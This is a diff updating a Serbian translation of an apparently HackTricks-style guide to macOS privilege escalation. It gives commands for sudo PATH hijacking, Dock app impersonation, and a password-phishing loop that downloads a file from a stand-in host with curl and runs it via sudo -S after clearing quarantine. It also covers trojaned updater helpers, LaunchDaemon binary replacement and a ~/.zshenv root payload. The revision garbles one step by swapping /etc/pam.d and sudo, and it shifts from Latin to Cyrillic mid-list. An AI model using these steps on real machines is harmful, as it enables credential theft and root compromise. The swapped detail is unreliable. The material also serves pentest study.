@@ -1,32 +1,32 @@
-# macOS Eskalacija privilegija
+# <span class="translation-source-anchor" id="macos-privilege-escalation"></span>Eskalacija privilegija u macOS-u
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## TCC eskalacija privilegija
+## <span class="translation-source-anchor" id="tcc-privilege-escalation"></span>TCC eskalacija privilegija
 
-Ako ste ovde došli tražeći TCC eskalaciju privilegija, idite na:
+Ako ste došli ovde tražeći TCC eskalaciju privilegija, idite na:
 
 
 {{#ref}}
 macos-security-protections/macos-tcc/
 {{#endref}}
 
-## Linux Privesc
+## <span class="translation-source-anchor" id="linux-privesc"></span>Eskalacija privilegija u Linuxu
 
-Mnoge tehnike eskalacije privilegija koje utiču na Linux ili druge sisteme slične Unixu primenljive su i na macOS. Pogledajte:
+Mnoge tehnike eskalacije privilegija koje utiču na Linux ili druge sisteme slične Unixu primenjuju se i na macOS. Pogledajte:
 
 
 {{#ref}}
 ../../linux-hardening/linux-basics/linux-privilege-escalation/README.md
 {{#endref}}
 
-## Interakcija sa korisnikom
+## <span class="translation-source-anchor" id="user-interaction"></span>Interakcija s korisnikom
 
-### Sudo Hijacking
+### <span class="translation-source-anchor" id="sudo-hijacking"></span>Preotimanje sudo-a
 
-Originalnu [Sudo Hijacking tehniku možete pronaći u objavi o eskalaciji privilegija u Linuxu](../../linux-hardening/linux-basics/linux-privilege-escalation/index.html#sudo-hijacking).
+Originalnu [tehniku otmice sudo komande možete pronaći u objavi o eskalaciji privilegija u Linuxu](../../linux-hardening/linux-basics/linux-privilege-escalation/index.html#sudo-hijacking).
 
-Međutim, macOS **zadržava** korisnikov **`PATH`** kada izvršava **`sudo`**. To znači da se ovaj napad može izvesti i **otimanjem drugih binarnih datoteka** koje žrtva ipak izvršava prilikom **pokretanja komande sudo:**
+Međutim, macOS **zadržava** korisnikov **`PATH`** kada pokrene **`sudo`**. To znači da bi se ovaj napad mogao izvesti i tako što bi se **oteli drugi izvršni fajlovi** koje žrtva i dalje pokreće pri **korišćenju komande sudo:**
 
 ```bash
 # Let's hijack ls in /opt/homebrew/bin, as this is usually already in the users PATH
@@ -43,20 +43,20 @@ chmod +x /opt/homebrew/bin/ls
 sudo ls
 ```
 
-Imajte na umu da je velika verovatnoća da korisnik koji koristi terminal ima **instaliran Homebrew**. Zato je moguće preuzeti kontrolu nad binarnim datotekama u **`/opt/homebrew/bin`**.
+Imajte na umu da će korisnik koji koristi terminal vrlo verovatno imati **instaliran Homebrew**. Zato je moguće oteti izvršne fajlove u direktorijumu **`/opt/homebrew/bin`**.
 
-### Imitiranje Dock-a
+### <span class="translation-source-anchor" id="dock-impersonation"></span>Lažno predstavljanje Dock-a
 
-Uz malo **social engineering** tehnika možete da se **predstavite kao, na primer, Google Chrome** u Dock-u i zapravo pokrenete svoju skriptu:
+Uz malo **socijalnog inženjeringa** , možete se **predstaviti kao, na primer, Google Chrome** u Dock-u, a zapravo izvršiti sopstvenu skriptu:
 
 {{#tabs}}
 {{#tab name="Chrome Impersonation"}}
-Nekoliko predloga:
+Neki predlozi:
 
-- Proverite da li je Chrome u Dock-u i, ako jeste, **uklonite** taj unos i **dodajte** **lažni** unos za **Chrome na istu poziciju** u nizu Dock-a.
+- Proverite da li se u Dock-u nalazi Chrome; ako ga ima, **uklonite** taj unos i **dodajte** **lažni** **unos za Chrome na isto mesto** u nizu Dock-a.
 
 <details>
-<summary>Skripta za imitiranje Chrome-a u Dock-u</summary>
+<summary>Skripta za lažno predstavljanje Chrome-a u Dock-u</summary>
 
 ```bash
 #!/bin/sh
@@ -135,11 +135,11 @@ killall Dock
 {{#tab name="Finder Impersonation"}}
 Neki predlozi:
 
-- **Ne možete ukloniti Finder iz Dock-a**, pa ako ćete ga dodati u Dock, možete postaviti lažni Finder odmah pored pravog. Da biste to uradili, morate **dodati lažni Finder na početak niza Dock-a**.
-- Druga opcija je da ga ne postavite u Dock, već samo da ga otvorite; „Finder traži dozvolu da kontroliše Finder“ nije toliko neobično.
-- Još jedna opcija za **eskalaciju privilegija na root bez traženja** lozinke uz grozan dijalog jeste da Finder zaista zatraži lozinku za izvršavanje privilegovane radnje:
-  - Zatražite od Finder-a da kopira novu datoteku **`sudo`** u **`/etc/pam.d`** (u promptu za lozinku pisalo bi da „Finder želi da kopira sudo“)
-  - Zatražite od Finder-a da kopira novi **Authorization Plugin** (možete kontrolisati ime datoteke, tako da bi u promptu za lozinku pisalo da „Finder želi da kopira Finder.bundle“)
+- **Ne možete ukloniti Finder iz Dock-a**, pa ako nameravate da ga dodate u Dock, možete postaviti lažni Finder odmah pored pravog. Da biste to uradili, morate **dodati unos za lažni Finder na početak niza Dock-a**.
+- Druga mogućnost je da ga ne postavite u Dock, već samo da ga otvorite; „Finder traži dozvolu za upravljanje Finder-om“ nije toliko čudno.
+- Druga mogućnost za **eskalaciju privilegija do root-a bez traženja** lozinke, uz odvratan dijalog, jeste da Finder zaista zatraži lozinku kako bi izvršio privilegovanu radnju:
+  - Zatražite od Finder-a da kopira novu datoteku **`/etc/pam.d`** u **`sudo`** („Finder želi da kopira sudo“ će pisati u dijalogu koji traži lozinku)
+  - Zatražite od Finder-a da kopira novi **dodatak za autorizaciju** (Možete odabrati ime datoteke tako da u dijalogu za unos lozinke piše „Finder želi da kopira Finder.bundle“)
 
 <details>
 <summary>Skripta za lažno predstavljanje Finder-a u Dock-u</summary>
@@ -219,13 +219,13 @@ killall Dock
 {{#endtab}}
 {{#endtabs}}
 
-### Password prompt phishing + sudo reuse
+### <span class="translation-source-anchor" id="password-prompt-phishing--sudo-reuse"></span>Fišing dijalogom za lozinku + ponovna upotreba sudo-a
 
-Malware često zloupotrebljava interakciju korisnika da bi **uhvatio lozinku koja omogućava korišćenje sudo-a** i ponovo je upotrebio programski. Uobičajen tok:
+Zlonamerni softver često zloupotrebljava interakciju korisnika da bi **uhvatio lozinku koja omogućava upotrebu sudo-a** i programski je ponovo koristio. Uobičajen tok:
 
-1. Identifikovati prijavljenog korisnika pomoću `whoami`.
-2. **Ponavljati upite za lozinku** dok `dscl . -authonly "$user" "$pw"` ne vrati uspešan rezultat.
-3. Keširati akreditive (npr. `/tmp/.pass`) i izvršavati privilegovane radnje pomoću `sudo -S` (lozinka preko standardnog ulaza).
+1. Identifikujte prijavljenog korisnika pomoću `whoami`.
+2. **Ponavljajte zahteve za lozinku** dok `dscl . -authonly "$user" "$pw"` ne vrati uspeh.
+3. Keširajte akreditive (npr. `/tmp/.pass`) i pokrećite privilegovane radnje pomoću `sudo -S` (lozinka preko standardnog ulaza).
 
 Primer minimalnog niza:
 
@@ -240,19 +240,19 @@ curl -o /tmp/update https://example.com/update
 printf '%s\n' "$pw" | sudo -S xattr -c /tmp/update && chmod +x /tmp/update && /tmp/update
 ```
 
-Ukradena lozinka se zatim može ponovo upotrebiti za **uklanjanje Gatekeeper karantina pomoću `xattr -c`**, kopiranje LaunchDaemons ili drugih privilegovanih datoteka i neinteraktivno pokretanje dodatnih faza.<sup>[[1]](#references)</sup>
+Ukradena lozinka zatim može ponovo da se upotrebi za **uklanjanje Gatekeeper karantina pomoću `xattr -c`**, kopiranje LaunchDaemon-a ili drugih privilegovanih datoteka i neinteraktivno pokretanje dodatnih faza.<sup>[[1]](#references)</sup>
 
-#### Provera uhvaćenih lozinki putem PAM-a
+#### <span class="translation-source-anchor" id="validating-captured-passwords-through-pam"></span>Provera uhvaćenih lozinki preko PAM-a
 
-Prompt za unos sigurnog teksta koji izgleda kao izvorni može prikupiti lozinku naloga i proveriti je u istom procesu putem PAM-a, umesto pokretanja `dscl`, `security` ili `osascript`. Pozivalac započinje PAM transakciju pomoću `pam_start`, prosleđuje lozinku putem callback funkcije za komunikaciju, poziva `pam_authenticate` i zatvara transakciju pomoću `pam_end`. Neuspešna provera može vratiti korisnika na polje za lozinku; uspešna provera potvrđuje lozinku bez pokretanja zasebnog procesa za verifikaciju. Sama PAM autentifikacija **ne** podiže privilegije pozivaoca niti ovlašćuje privilegovane operacije.<sup>[[9]](#references)[[10]](#references)</sup>
+Upit za lozinku sa bezbednim poljem za unos, koji izgleda kao izvorni, može da prikupi lozinku korisničkog naloga i proveri je u istom procesu putem PAM-a, umesto pokretanja `dscl`, `security` ili `osascript`. Pozivalac pokreće PAM transakciju pomoću `pam_start`, prosleđuje unetu lozinku putem povratnog poziva za razgovor, poziva `pam_authenticate` i zatvara transakciju pomoću `pam_end`. Neuspešna provera može da vrati korisnika u polje za lozinku; uspešna provera potvrđuje lozinku bez pokretanja zasebnog procesa za verifikaciju. Sama PAM autentifikacija **ne** daje pozivaocu veća ovlašćenja niti odobrava privilegovane operacije.<sup>[[9]](#references)[[10]](#references)</sup>
 
-Ako se lozinke za prijavu i Keychain podudaraju, uhvaćena lozinka može se koristiti i za operacije koje zahtevaju trenutnu Keychain lozinku; pogledajte [ograničenja ACL-a i liste particija za Keychain](../macos-red-teaming/macos-keychain.md).<sup>[[10]](#references)</sup>
+Ako se lozinke za prijavu i Keychain podudaraju, uhvaćena lozinka može da se upotrebi i za radnje koje zahtevaju aktuelnu lozinku za Keychain; pogledajte [ograničenja ACL-a i liste particija za Keychain](../macos-red-teaming/macos-keychain.md).<sup>[[10]](#references)</sup>
 
-## Noviji vektori specifični za macOS (2023–2026)
+## <span class="translation-source-anchor" id="newer-macos-specific-vectors-20232026"></span>Noviji vektori specifični za macOS (2023–2026)
 
-### Zastareli `AuthorizationExecuteWithPrivileges` i dalje se može koristiti
+### <span class="translation-source-anchor" id="deprecated-authorizationexecutewithprivileges-still-usable"></span>Zastareli `AuthorizationExecuteWithPrivileges` i dalje može da se koristi
 
-`AuthorizationExecuteWithPrivileges` je zastareo od verzije 10.7, ali **i dalje radi na Sonoma/Sequoia**. Mnogi komercijalni programi za ažuriranje pokreću `/usr/libexec/security_authtrampoline` sa nepouzdanom putanjom. Ako korisnik može da upisuje u ciljnu binarnu datoteku, možete postaviti trojan i iskoristiti legitimni prompt:
+`AuthorizationExecuteWithPrivileges` je zastareo od verzije 10.7, ali **i dalje radi u Sonoma/Sequoia**. Mnogi komercijalni programi za ažuriranje pozivaju `/usr/libexec/security_authtrampoline` sa putanjom kojoj se ne veruje. Ako ciljni binarni fajl može da menja korisnik, možete podmetnuti trojanca i iskoristiti legitimni upit za lozinku:
 
 ```bash
 # find vulnerable helper calls
@@ -264,14 +264,14 @@ chmod +x /Users/me/Library/Application\ Support/Target/helper
 # when the app updates, the root prompt spawns your payload
 ```
 
-Kombinujte sa **trikovima za maskiranje iznad** kako biste prikazali uverljiv dijalog za lozinku.
+Kombinujte ovo sa **prethodno opisanim trikovima za lažno predstavljanje** da biste prikazali uverljiv dijalog za lozinku.
 
 
-### Trijaža privilegovanih pomoćnih programa / XPC
+### <span class="translation-source-anchor" id="privileged-helper--xpc-triage"></span>Analiza privilegovanih pomoćnih programa / XPC-a
 
-Mnogi moderni privescs u macOS-u koje izazivaju third-party softver prate isti obrazac: **root LaunchDaemon** izlaže **Mach/XPC servis** iz direktorijuma **`/Library/PrivilegedHelperTools`**, a zatim pomoćni program ili **ne proverava klijenta**, proverava ga **prekasno** (PID race) ili izlaže **root metodu** koja koristi **putanju/skriptu pod kontrolom korisnika**. Ovo je klasa grešaka koja stoji iza mnogih nedavnih ranjivosti pomoćnih programa u VPN klijentima, pokretačima igara i programima za ažuriranje.<sup>[[2]](#references)</sup>
+Mnoge moderne ranjivosti za podizanje privilegija u macOS-u, koje pogađaju programe trećih strana, prate isti obrazac: **LaunchDaemon sa ovlašćenjima root-a** izlaže **Mach/XPC servis** iz direktorijuma **`/Library/PrivilegedHelperTools`**, a zatim pomoćni program ili **ne proverava klijenta**, proverava ga **prekasno** (trka u PID-u) ili izlaže **metod sa ovlašćenjima root-a** koji koristi **putanju/skriptu pod kontrolom korisnika**. Ova klasa grešaka stoji iza mnogih nedavnih propusta u pomoćnim programima VPN klijenata, pokretača igara i programa za ažuriranje.<sup>[[2]](#references)</sup>
 
-Brza kontrolna lista za trijažu:
+Kontrolna lista za brzu trijažu:
 
 ```bash
 ls -l /Library/PrivilegedHelperTools /Library/LaunchDaemons
@@ -283,19 +283,36 @@ for f in /Library/PrivilegedHelperTools/*; do
 done
 ```
 
-Posebnu pažnju obratite na helpere koji:
+Posebno obratite pažnju na pomoćne programe koji:
 
-- nastavljaju da prihvataju zahteve **nakon deinstalacije** jer je job ostao učitan u `launchd`
-- izvršavaju skripte ili čitaju konfiguraciju iz putanja kao što je **`/Applications/...`** ili drugih putanja u koje mogu da upisuju korisnici koji nisu root
-- oslanjaju se na proveru peer-a zasnovanu na **PID-u** ili samo na **bundle-id-u**, koja može biti podložna race uslovima
+- nastavljaju da prihvataju zahteve **nakon deinstalacije** zato što je posao ostao učitan u `launchd`
+- izvršavaju skripte ili čitaju konfiguraciju iz **`/Applications/...`** ili drugih putanja u koje mogu da upisuju korisnici koji nisu root
+- ослањају се на **проверу засновану на PID-у** или **проверу само према ID-у пакета** , које се могу злоупотребити услед трке
 
-Više detalja o greškama u autorizaciji helpera potražite na [ovoj stranici](macos-proces-abuse/macos-ipc-inter-process-communication/macos-xpc/macos-xpc-authorization.md).
+За више детаља о грешкама у ауторизацији помоћних програма погледајте [ову страницу](macos-proces-abuse/macos-ipc-inter-process-communication/macos-xpc/macos-xpc-authorization.md).
 
-### Nasleđivanje okruženja skripti PackageKit-a (CVE-2024-27822)
+### <span class="translation-source-anchor" id="filesystem-paths-passed-to-a-root-shell"></span>Путање до датотека прослеђене коренској љусци
 
-Pre nego što je Apple ispravio ovaj problem u verzijama **Sonoma 14.5**, **Ventura 13.6.7** i **Monterey 12.7.5**, instalacije koje je korisnik pokrenuo preko **`Installer.app`** / **`PackageKit.framework`** mogle su da izvrše **PKG skripte kao root u okruženju trenutnog korisnika**. To znači da bi paket koji koristi **`#!/bin/zsh`** učitao napadačev **`~/.zshenv`** i pokrenuo ga kao **root** kada žrtva instalira paket.<sup>[[3]](#references)</sup>
+Привилеговани агент за надгледање датотека може да претвори обично креирање датотеке у извршавање кода ако форматира путању `srcFile` или `trgfile` из догађаја у команду и покрене је помоћу `NSTask` као `/bin/bash -c`. У пријављеним верзијама Proofpoint ITM macOS агента 4.4.3.148–5.0.1, основни FAM сервис је то радио када је OneDrive Known Folder Move (KFM) пријавио промене у управљаном директоријуму `~/Documents` или `~/Desktop`. Двоструки наводници око путање је **нису** заштитили: Bash и даље извршава `$(...)` и обрнуте наводнике унутар двоструких наводника.<sup>[[11]](#references)</sup>
 
-Ovo je posebno zanimljivo kao **logic bomb**: potrebni su vam samo početni pristup korisničkom nalogu i shell startup fajl u koji možete da upisujete, a zatim čekate da korisnik pokrene bilo koji ranjivi instalacioni program zasnovan na **zsh-u**. Ovo se uglavnom **ne** odnosi na primene preko **MDM/Munki**, jer se one izvršavaju u okruženju root korisnika.<sup>[[3]](#references)</sup>
+За овлашћено тестирање потврдите да се FAM покреће као root и прима догађаје из директоријума којим управља OneDrive KFM. Контролисано име датотеке мора дословно да садржи синтаксу љуске, без њеног извршавања у љусци из које се датотека креира. Име датотеке не може да садржи `/`, па се замена која садржи путању не може користити као једно име датотеке. Проверите ефективни идентитет сервиса уместо да га закључујете на основу власништва над маркерском датотеком.<sup>[[11]](#references)</sup>
+
+**Неисправна проба са именом датотеке:** Пример испод не креира жељену датотеку. `/` у дословној замени третира се као сепаратор путање, а не као део имена датотеке, па коначним читањем није могуће потврдити извршавање са root привилегијама.<sup>[[11]](#references)</sup>
+
+```bash
+touch "$HOME/Documents/"'$(id > /tmp/fam-root-proof)'
+cat /tmp/fam-root-proof
+```
+
+Иста грешка са прослеђивањем путање љусци јавила се и током провера ознака Microsoft Information Protection (MIP) на датотекама `.docx`, `.xlsx` и `.pptx`: `OITMIPLabels.initWithFile:` је састављао команду љуске за `/usr/bin/file`, док је `getXMLFromDoc:` састављао команду за `unzip -p` и `docProps/custom.xml`. Ово је **алтернативни начин покретања исте инјекције**, а не засебан механизам експлоатације; пре тестирања потврдите да функција за обраду ознака заиста обрађује контролисану датотеку.<sup>[[11]](#references)</sup>
+
+При бинарној анализи прегледајте места позива `NSTask setLaunchPath:` у Mach-O агенту за ARM64, пратите употребу стринга `/bin/bash` и испратите аргументе `NSString stringWithFormat:` до путања догађаја система датотека или докумената. Користите `fs_usage` да бисте повезали креирање датотеке, испоруку преко FileProvider-а и обраду у сервису. Пријављене методе користиле су исти образац покретања љуске; погледајте [преглед macOS апликација](macos-apps-inspecting-debugging-and-fuzzing/index.html#fs_usage) за основе праћења.<sup>[[11]](#references)</sup>
+
+### <span class="translation-source-anchor" id="packagekit-script-environment-inheritance-cve-2024-27822"></span>Наслеђивање окружења скрипти PackageKit-а (CVE-2024-27822)
+
+Док Apple то није исправио у **Sonoma 14.5**, **Ventura 13.6.7** и **Monterey 12.7.5**, инсталације које покрене корисник преко **`Installer.app`** / **`PackageKit.framework`** могле су да извршавају **PKG скрипте као root, у окружењу тренутног корисника**. То значи да би пакет који користи **`#!/bin/zsh`** учитао нападачеву датотеку **`~/.zshenv`** и покренуо је са привилегијама **root** када би жртва инсталирала пакет.<sup>[[3]](#references)</sup>
+
+Ово је посебно занимљиво као **логичка бомба**: потребни су вам само почетни приступ корисничком налогу и датотека за покретање љуске у коју можете да уписујете, након чега чекате да корисник покрене било који рањиви инсталатер заснован на **zsh** . Ово се углавном **не** односи на примене преко **MDM/Munki** , јер се оне извршавају у окружењу root корисника.<sup>[[3]](#references)</sup>
 
 ```bash
 # inspect a vendor pkg for shell-based install scripts
@@ -307,20 +324,20 @@ rg -n '^#!/bin/(zsh|bash)' /tmp/target-pkg
 echo 'id > /tmp/pkg-root' >> ~/.zshenv
 ```
 
-Ako želite detaljnije da istražite zloupotrebu specifičnu za instalatore, pogledajte i [ovu stranicu](macos-files-folders-and-binaries/macos-installers-abuse.md).
+Ако желите детаљнији преглед злоупотребе специфичне за инсталатере, погледајте и [ову страницу](macos-files-folders-and-binaries/macos-installers-abuse.md).
 
-### Kolizija odredišta instalatora preko `.localized`
+### <span class="translation-source-anchor" id="installer-destination-collision-via-localized"></span>Sukob odredišta instalacije putem `.localized`
 
-Neki instalatori trećih strana registruju root LaunchDaemon čija je izvršna datoteka navedena fiksnom putanjom unutar `/Applications/Target.app`. Ako napadač može prvi da kreira taj bundle sa **drugačijim identifikatorom bundle-a**, Installer može da sačuva mamac i smesti pravu aplikaciju u `/Applications/Target.localized/Target.app`. Daemon i dalje pokazuje na prvobitnu putanju. Zato izvršna datoteka pod kontrolom napadača, smeštena unutar mamac-bundle-a, kasnije može da se pokrene kao root.<sup>[[8]](#references)</sup>
+Neki instalacioni programi trećih strana registruju osnovni LaunchDaemon čija je izvršna datoteka navedena fiksnom putanjom unutar `/Applications/Target.app`. Ako napadač može prvi da kreira taj paket aplikacije sa **drugačijim identifikatorom paketa**, Installer može da sačuva mamac i smesti pravu aplikaciju u `/Applications/Target.localized/Target.app`. Daemon i dalje pokazuje na prvobitnu putanju. Zato izvršna datoteka koju kontroliše napadač unutar paketa-mamca kasnije može da se pokrene kao root.<sup>[[8]](#references)</sup>
 
 Važni preduslovi su:<sup>[[8]](#references)</sup>
 
-1. Napadač može da kreira ili kontroliše očekivanu putanju aplikacije.
-2. Paket ne uklanja konfliktni bundle.
-3. Privilegovani posao koristi hardkodiranu putanju unutar tog bundle-a.
-4. Korisnik ili MDM tok rada instalira paket i registruje posao.
+1. Napadač može da kreira očekivanu putanju aplikacije ili da je kontroliše.
+2. Paket ne uklanja aplikaciju koja je u sukobu.
+3. Privilegovani zadatak koristi hardkodiranu putanju unutar te aplikacije.
+4. Korisnik ili MDM procedura instalira paket i registruje zadatak.
 
-Potražite premeštene bundle-ove, a zatim pregledajte ciljeve LaunchDaemon-a pomoću enumeracione petlje u sledećem odeljku:<sup>[[8]](#references)</sup>
+Potražite premeštene pakete aplikacija, a zatim pregledajte odredišta LaunchDaemon-a pomoću petlje za nabrajanje u sledećem odeljku:<sup>[[8]](#references)</sup>
 
 ```bash
 find /Applications -type d -name '*.localized' -prune -print
@@ -329,13 +346,13 @@ for app in /Applications/*.app; do
 done
 ```
 
-Bezbedniji installer razrešava konačnu lokaciju bundle-a i čuva privilegovane izvršne datoteke na lokaciji u vlasništvu root-a, kao što je `/Library/PrivilegedHelperTools`. Takođe treba da proveri vlasništvo i potpis koda pre registrovanja ili pokretanja job-a.<sup>[[8]](#references)</sup>
+Bezbedniji instalacioni program utvrđuje konačnu lokaciju paketa aplikacije i čuva privilegovane izvršne datoteke na lokaciji u vlasništvu root-a, kao što je `/Library/PrivilegedHelperTools`. Takođe treba da proveri vlasništvo i potpis koda pre registracije ili pokretanja zadatka.<sup>[[8]](#references)</sup>
 
-### Hijack upisivog cilja LaunchDaemon-a
+### <span class="translation-source-anchor" id="writable-launchdaemon-target-hijack"></span>Otmica upisivog odredišta LaunchDaemon-a
 
-plist za LaunchDaemon može biti u vlasništvu root-a, dok `Program` ili prvi unos u `ProgramArguments` upućuje na direktorijum u koji korisnik može da upisuje. Proverite **celu putanju**, a ne samo dozvole izvršne datoteke. Ako je nadređeni direktorijum upisiv, napadač može da preimenuje izvršnu datoteku u vlasništvu root-a i na istu putanju postavi zamenu. Zamena se pokreće kao root pri sledećem pokretanju job-a. Dovoljan je restart sistema ili uobičajeno ponovno pokretanje servisa. Napadaču nije potrebna dozvola da pokrene `launchctl bootstrap` u sistemskom domenu.<sup>[[7]](#references)</sup>
+Plist za LaunchDaemon može biti u vlasništvu root-a, dok njegovo polje `Program` ili prvi unos u `ProgramArguments` upućuje na direktorijum u koji korisnik može da upisuje. Proverite **celu putanju**, a ne samo dozvole izvršne datoteke. Ako se u nadređeni direktorijum može upisivati, napadač može da preimenuje izvršnu datoteku u vlasništvu root-a i na istoj putanji napravi njenu zamenu. Zamena se pokreće kao root pri sledećem pokretanju zadatka. Dovoljno je ponovno pokretanje računara ili uobičajeno ponovno pokretanje usluge. Napadaču nisu potrebne dozvole za pokretanje komande `launchctl bootstrap` u sistemskom domenu.<sup>[[7]](#references)</sup>
 
-Prvo izlistajte svako odredište i njegov neposredno nadređeni direktorijum:<sup>[[7]](#references)</sup>
+Najpre nabrojte svako odredište i njegov neposredno nadređeni direktorijum:<sup>[[7]](#references)</sup>
 
 ```bash
 for p in /Library/LaunchDaemons/*.plist; do
@@ -348,7 +365,7 @@ for p in /Library/LaunchDaemons/*.plist; do
 done
 ```
 
-Kada su datoteka ili njen nadređeni direktorijum upisivi, sačuvajte originalni binary i zamenite putanju izvršnim payload-om. Zatim sačekajte da se već učitani daemon ponovo pokrene.<sup>[[7]](#references)</sup>
+Kada je datoteka ili njen nadređeni direktorijum upisiv, sačuvajte originalnu binarnu datoteku i zamenite putanju izvršnim korisnim sadržajem. Zatim sačekajte da se već učitani daemon ponovo pokrene.<sup>[[7]](#references)</sup>
 
 ```bash
 target=/path/from/the/plist
@@ -357,9 +374,9 @@ cp /tmp/payload "$target"
 chmod 755 "$target"
 ```
 
-### XNU SMR trka oko pokazivača credentials (CVE-2025-24118)
+### <span class="translation-source-anchor" id="xnu-smr-credential-pointer-race-cve-2025-24118"></span>Uslov trke oko pokazivača na akreditive XNU SMR (CVE-2025-24118)
 
-Ranjiva putanja `kauth_cred_proc_update` ažurirala je `proc_ro.p_ucred` pomoću neatomskog API-ja `zalloc_ro_mut`, dok su SMR čitači učitavali pokazivač bez zaključavanja. Javni okidač koristi posebno pripremljenu setgid binarnu datoteku. Jedna nit naizmenično menja svoj stvarni i efektivni ID grupe, dok druga nit neprekidno poziva sistemski poziv kao što je `getgid()`.<sup>[[4]](#references)</sup>
+Ranjiva putanja `kauth_cred_proc_update` ažurirala je `proc_ro.p_ucred` pomoću neatomskog API-ja `zalloc_ro_mut` dok su SMR čitači učitavali pokazivač bez zaključavanja. Javno dostupan okidač koristi posebno pripremljenu setgid binarnu datoteku. Jedna nit naizmenično menja stvarni i efektivni ID grupe, dok druga nit više puta poziva sistemski poziv kao što je `getgid()`.<sup>[[4]](#references)</sup>
 
 ```c
 // Writer thread inside a setgid binary
@@ -371,33 +388,33 @@ while (1) {
 while (1) observed_gid = getgid();
 ```
 
-Tretirajte ovo kao **race primitive**, a ne kao gotov root exploit. Objavljeni PoC demonstrira pokvareni pokazivač na kredencijale. Često se završava panic-om kernela. Istraživač je reprodukovao korupciju samo na Intel-u i nije omogućio determinističku kontrolu nad rezultujućim objektom kredencijala. Apple je u macOS 15.3 promenio ažuriranje tako da koristi atomsku zamenu pokazivača.<sup>[[4]](#references)</sup>
+Tretirajte ovo kao **primitiv za izazivanje uslova trke**, a ne kao gotov exploit za dobijanje root pristupa. Objavljeni PoC demonstrira neispravan, delimično upisan pokazivač na akreditive. Obično se završava panikom kernela. Istraživač je reprodukovao oštećenje samo na Intelu i nije obezbedio determinističku kontrolu nad rezultujućim objektom akreditiva. Apple je promenio ažuriranje tako da koristi atomsku zamenu pokazivača u macOS-u 15.3.<sup>[[4]](#references)</sup>
 
-### SIP bypass preko Migration assistant („Migraine“, CVE-2023-32369)
+### <span class="translation-source-anchor" id="sip-bypass-via-migration-assistant-migraine-cve-2023-32369"></span>Zaobilaženje SIP-a putem Migration Assistant-a („Migraine“, CVE-2023-32369)
 
-Čak i ako već imate root, SIP i dalje blokira upisivanje na sistemske lokacije. Greška **Migraine** zloupotrebljava Migration Assistant entitlement `com.apple.rootless.install.heritable` kako bi pokrenula podređeni proces koji nasleđuje SIP bypass i prepisuje zaštićene putanje (npr. `/System/Library/LaunchDaemons`).<sup>[[5]](#references)</sup> Lanac:
+Čak i kada već imate root pristup, SIP i dalje blokira upisivanje na sistemske lokacije. Greška **Migraine** zloupotrebljava ovlašćenje Migration Assistant-a `com.apple.rootless.install.heritable` da pokrene podređeni proces koji nasleđuje zaobilaženje SIP-a i prepisuje zaštićene putanje (npr. `/System/Library/LaunchDaemons`).<sup>[[5]](#references)</sup> Lanac:
 
-1. Dobijte root na aktivnom sistemu.
-2. Aktivirajte `systemmigrationd` pomoću posebno pripremljenog stanja tako da pokrene binarnu datoteku koju kontroliše napadač.
-3. Iskoristite nasleđeni entitlement da izmenite datoteke zaštićene SIP-om, uz zadržavanje izmena i nakon ponovnog pokretanja.
+1. Dobiti root pristup na aktivnom sistemu.
+2. Aktivirati `systemmigrationd` pomoću posebno oblikovanog stanja tako da pokrene binarnu datoteku pod kontrolom napadača.
+3. Iskoristiti nasleđeno ovlašćenje za izmenu datoteka zaštićenih SIP-om, uz trajno zadržavanje izmene i nakon ponovnog pokretanja.
 
-### NSPredicate/XPC krijumčarenje izraza (klasa grešaka CVE-2023-23530/23531)
+### <span class="translation-source-anchor" id="nspredicatexpc-expression-smuggling-cve-2023-2353023531-bug-class"></span>Prokrijumčarenje izraza NSPredicate/XPC (klasa grešaka CVE-2023-23530/23531)
 
-Više Apple daemon-a prihvata **NSPredicate** objekte preko XPC-a i proverava samo polje `expressionType`, koje kontroliše napadač. Kreiranjem predikata koji izvršava proizvoljne selektore možete postići **izvršavanje koda u root/system XPC servisima** (npr. `coreduetd`, `contextstored`). U kombinaciji sa početnim zaobilaženjem app sandbox-a, ovo omogućava **eskalaciju privilegija bez upita korisniku**. Potražite XPC endpoint-e koji deserijalizuju predikate, a nemaju robusnu visitor implementaciju.<sup>[[6]](#references)</sup>
+Više Apple demona prihvata objekte **NSPredicate** putem XPC-a i proverava samo polje `expressionType`, koje je pod kontrolom napadača. Oblikovanjem predikata koji izračunava proizvoljne selektore možete postići **izvršavanje koda u root/system XPC servisima** (npr. `coreduetd`, `contextstored`). U kombinaciji s početnim izlaskom iz aplikacionog sandboxa, to omogućava **eskalaciju privilegija bez upita korisniku**. Potražite XPC krajnje tačke koje deserijalizuju predikate i nemaju robusnu visitor implementaciju.<sup>[[6]](#references)</sup>
 
-## TCC - Eskalacija root privilegija
+## <span class="translation-source-anchor" id="tcc---root-privilege-escalation"></span>TCC – eskalacija root privilegija
 
-### CVE-2020-9771 - TCC bypass i eskalacija privilegija preko mount_apfs
+### <span class="translation-source-anchor" id="cve-2020-9771---mount_apfs-tcc-bypass-and-privilege-escalation"></span>CVE-2020-9771 - zaobilaženje TCC-a i eskalacija privilegija pomoću mount_apfs
 
-**Bilo koji korisnik** (čak i oni bez privilegija) može da kreira i montira Time Machine snimak stanja pomoću `-o noowners` i **pristupi SVIM datotekama** tog snimka, zaobilazeći provere vlasništva na aktivnom volumenu. Jedina potrebna privilegija je da aplikacija koja se koristi (kao što je `Terminal`) ima **Full Disk Access** (`kTCCServiceSystemPolicyAllfiles`).
+**Bilo koji korisnik** (čak i korisnik bez privilegija) može da kreira i montira Time Machine snimak pomoću opcije `-o noowners` i da **pristupi SVIM datotekama** u tom snimku, zaobilazeći provere vlasništva na aktivnom volumenu. Jedina potrebna privilegija jeste da aplikacija koja se koristi (kao što je `Terminal`) ima **pun pristup disku** (`kTCCServiceSystemPolicyAllfiles`).
 
-Komande i kompletno objašnjenje nalaze se na stranici TCC bypasses:
+Komande i potpuno objašnjenje nalaze se na stranici o zaobilaženjima TCC-a:
 
 {{#ref}}
 macos-security-protections/macos-tcc/macos-tcc-bypasses/README.md
 {{#endref}}
 
-## Osetljive informacije
+## <span class="translation-source-anchor" id="sensitive-information"></span>Osetljive informacije
 
 Ovo može biti korisno za eskalaciju privilegija:
 
@@ -406,19 +423,18 @@ Ovo može biti korisno za eskalaciju privilegija:
 macos-files-folders-and-binaries/macos-sensitive-locations.md
 {{#endref}}
 
-
-
 {{#include ../../banners/hacktricks-training.md}}
 
-## <span class="translation-source-anchor" id="references"></span>Литература
+## <span class="translation-source-anchor" id="references"></span>Literatura
 
-- [1] [Pentest Partners - 2025, godina Infostealer-a](https://www.pentestpartners.com/security-blog/2025-the-year-of-the-infostealer/)
